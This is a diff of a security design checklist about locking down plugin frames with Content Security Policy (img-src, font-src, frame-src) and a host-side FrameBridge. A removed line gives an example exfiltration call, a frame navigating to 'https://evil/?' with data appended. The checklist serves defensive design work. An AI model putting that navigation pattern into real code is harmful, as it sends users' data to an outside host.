@@ -80,11 +80,22 @@ afterCommit hooks and three unrelated webhook proposals. Plugin state
       instead of a direct `fetch` from the frame.
 - [ ] `img-src 'self' data: blob:` and `font-src 'self' data:`: a remote
       image or font URL can carry data in its query string.
-- Known gap: a frame can navigate itself (`location = 'https://evil/?' +
-  data`). No CSP directive blocks a document navigating itself
-  (`navigate-to` was dropped from CSP). Closing it needs the frame to hold no
-  data worth stealing without the host (later steps), or a host-side
-  watchdog that tears down a frame whose document changed.
+- [x] A frame navigating itself. The frame's own CSP has no say in this
+      (`navigate-to` was dropped from CSP), but the embedding page's has:
+      `frame-src` is checked on every navigation of a child frame, also one
+      the frame starts itself. The app page sends `frame-src` with this
+      server's own names only (`spa_csp` in
+      `server/src/handlers/single_page_app.rs`), and the host serves one
+      document per frame (`FrameBridge`: a second load ends the bridge, and a
+      shell that asks gets a private `MessagePort`).
+- Still open: the desktop shell keeps `http:` and `https:` in `frame-src`
+  (`desktop/tauri.conf.json`), because it shows app frames from whichever
+  server the person connected, which is not known at build time and is often
+  a plain-http server on the local network. A web app pointed at a server
+  that is not one of its own server's names shows app and plugin frames from
+  that server only when the operator lists it (`--frame-sources`). Drawing
+  those frames from the page itself (`srcdoc`, as for an unhosted drive)
+  would let both policies name no remote origin at all.
 
 ### 1. One host ABI (pre-v1)
 
